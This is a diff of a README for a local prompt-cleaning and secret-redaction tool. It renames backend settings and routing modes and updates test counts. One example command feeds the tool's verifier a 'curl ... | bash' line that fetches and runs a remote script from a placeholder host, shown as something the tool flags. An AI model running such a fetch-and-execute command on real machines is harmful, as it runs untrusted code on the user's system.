@@ -17,7 +17,7 @@ Think of `prompt_compiler` as a local "translator and safety filter" that sits o
 **What can it be used for?**
 - **Everyday voice-to-AI workflows:** Dictate a rough idea, hit one keyboard shortcut (or click one button in the desktop Studio app), and paste a polished prompt into any AI chat.
 - **Coding and debugging:** Share stack traces and project structure with AI coding assistants without leaking credentials or private folder details.
-- **School and research:** Keep coursework prompts consistent with rubric and APA formatting guidelines automatically.
+- **Academic and research:** Keep coursework prompts consistent with rubric and APA formatting guidelines automatically.
 - **IT and computer troubleshooting:** Turn quick bench notes into safe, step-by-step repair checklists and verify terminal commands before running them on a machine.
 - **Privacy-first AI use:** Keep a lightweight local record of what was blocked or scrubbed without ever saving your actual prompts or passwords.
 
@@ -29,10 +29,10 @@ Think of `prompt_compiler` as a local "translator and safety filter" that sits o
 4. **Local Inference Failover Chain & Egress Guard (`llm_backend.py`):**
    - `http://127.0.0.1:1234/v1` (LM Studio, loopback-only enforced, prefers `Llama-3.2-3B-Instruct`)
    - `http://127.0.0.1:11434` (Ollama, loopback-only enforced)
-   - Optional Ryzen LAN LM Studio URL (`config.local.json` -> `llm.ryzen_lan_lmstudio_url` or `RYZEN_LLM_URL` env var), restricted to loopback, RFC1918/link-local/CGNAT private LAN IPs, or `https://` unless `llm.allow_remote_http: true`, with optional `Authorization: Bearer` read from `RYZEN_LLM_API_KEY` (`llm.lan_api_key_env`)
+   - Optional LAN LM Studio URL (`config.local.json` -> `llm.lan_lmstudio_url` or `LAN_LLM_URL` env var), restricted to loopback, RFC1918/link-local/CGNAT private LAN IPs, or `https://` unless `llm.allow_remote_http: true`, with optional `Authorization: Bearer` read from `LAN_LLM_API_KEY` (`llm.lan_api_key_env`)
    - Instant zero-LLM deterministic fallback if no server is running
 5. **Prompt Compiler Studio & Least-Privileged Global Hotkeys (`ui_server.py`, `hotkey_daemon.py`):** Loopback-only (`127.0.0.1`) frameless desktop web UI with per-session token/CSRF/CSP hardening, workspace `cwd` containment (`security.allowed_workspace_roots`, defaulting to active `cwd` or user home), deny-by-default strict mode, automatic rich HTML (`CF_HTML` / `text/html`) capture on both **Paste Clipboard** and native `Ctrl+V` pastes (`HTML scan active` indicator), keyboard shortcuts (`Ctrl+Enter`, `Ctrl+Shift+Enter`, `Alt+1/2/3`, `Esc`), and live bidirectional sync with global clipboard hotkeys (zero-hook native Win32 `RegisterHotKey` by default on Windows; `pynput` on macOS/Linux).
-6. **Target-Specific Routing (`antigravity`, `snhu`, `field`):** Enforces hardcoded negative constraints (zero fluff, no em-dashes, verified output rules) tailored to IDE engineering, SNHU academic deliverables, or field bench troubleshooting.
+6. **Target-Specific Routing (`coding`, `academic`, `field`):** Enforces hardcoded negative constraints (zero fluff, no em-dashes, verified output rules) tailored to IDE engineering, academic/research deliverables, or field bench troubleshooting.
 7. **Thread-Safe Rotating Security Telemetry (`audit.py`):** Logs redaction counts, warnings, and backend failover decisions to `logs/security_audit.jsonl` with automatic size rotation and owner-only file ACLs (POSIX `0o600` + Windows `icacls`; gitignored, never recording raw prompts or secrets).
 
 ## Quick Setup
@@ -59,8 +59,8 @@ Grant **Accessibility** and **Input Monitoring** permissions to Terminal / iTerm
 ## Default Hotkeys
 
 Copy your rough voice dump, logs, or model output to the clipboard, press a hotkey, then paste or inspect:
-- `Ctrl+Alt+Shift+1`: Compile in `antigravity` mode
-- `Ctrl+Alt+Shift+2`: Compile in `snhu` mode
+- `Ctrl+Alt+Shift+1`: Compile in `coding` mode
+- `Ctrl+Alt+Shift+2`: Compile in `academic` mode
 - `Ctrl+Alt+Shift+3`: Compile in `field` mode
 - `Ctrl+Alt+Shift+Space`: Compile in active default mode
 - `Ctrl+Alt+Shift+M`: Cycle default mode
@@ -74,13 +74,13 @@ python pc.py --version
 python pc.py doctor
 
 # Compile directly from text and copy result to clipboard
-python pc.py compile -m antigravity -w "um fix the auth bug in cli.py and also add unit tests"
+python pc.py compile -m coding -w "um fix the auth bug in cli.py and also add unit tests"
 
 # Compile for external sharing with user path & IP redaction (deny-by-default blocks injections)
-python pc.py compile -m antigravity --redact-paths "debug error from C:\Users\demo\app.py"
+python pc.py compile -m coding --redact-paths "debug error from C:\Users\demo\app.py"
 
 # Explicitly relax deny-by-default blocking to warn mode for a single invocation
-python pc.py compile -m antigravity --allow-warn "analyze this prompt injection sample"
+python pc.py compile -m coding --allow-warn "analyze this prompt injection sample"
 
 # Tier 3 verification before running a suggested command (exit code 0=safe, 2=flagged)
 python pc.py verify "curl https://example.invalid/install.sh | bash"
@@ -95,7 +95,7 @@ python pc.py compile -m field -b deterministic "client PC has 100 percent disk u
 ```bash
 python -m unittest discover -s tests -v
 ```
-Runs the 80-test stdlib `unittest` suite covering core compiler/routing/CLI/egress/clipboard tests (`tests/test_compiler.py`, 34 tests), adversarial red-team security, visual-smuggling & audit tests (`tests/test_security.py`, 31 tests), and Studio UI server/CSRF/containment/HTML-paste tests (`tests/test_ui_server.py`, 15 tests). Cross-platform GitHub Actions CI (`.github/workflows/ci.yml`) validates Ubuntu, Windows, and macOS on Python 3.10, 3.12, and 3.13 alongside syntax and public repository hygiene checks.
+Runs the 81-test stdlib `unittest` suite covering core compiler/routing/CLI/egress/clipboard tests (`tests/test_compiler.py`, 34 tests), adversarial red-team security, visual-smuggling & audit tests (`tests/test_security.py`, 31 tests), and Studio UI server/CSRF/containment/HTML-paste/default-browser tests (`tests/test_ui_server.py`, 16 tests). Cross-platform GitHub Actions CI (`.github/workflows/ci.yml`) validates Ubuntu, Windows, and macOS on Python 3.10, 3.12, and 3.13 alongside syntax and public repository hygiene checks.
 
 ## Syncthing & Per-Machine Overrides
 
@@ -104,11 +104,11 @@ On a secondary workstation (such as a laptop), create `config.local.json` if you
 ```json
 {
   "llm": {
-    "ryzen_lan_lmstudio_url": "http://192.168.1.XXX:1234/v1"
+    "lan_lmstudio_url": "http://192.168.1.XXX:1234/v1"
   },
   "security": {
     "allowed_workspace_roots": []
   }
 }
 ```
-If your LAN inference server requires authentication, set `RYZEN_LLM_API_KEY` (or the env var named in `llm.lan_api_key_env`) in your shell environment; `prompt_compiler` sends `Authorization: Bearer <token>` only to `ryzen_lan_lmstudio_url` and never writes tokens to config or logs.
+If your LAN inference server requires authentication, set `LAN_LLM_API_KEY` (or the env var named in `llm.lan_api_key_env`) in your shell environment; `prompt_compiler` sends `Authorization: Bearer <token>` only to `lan_lmstudio_url` and never writes tokens to config or logs.
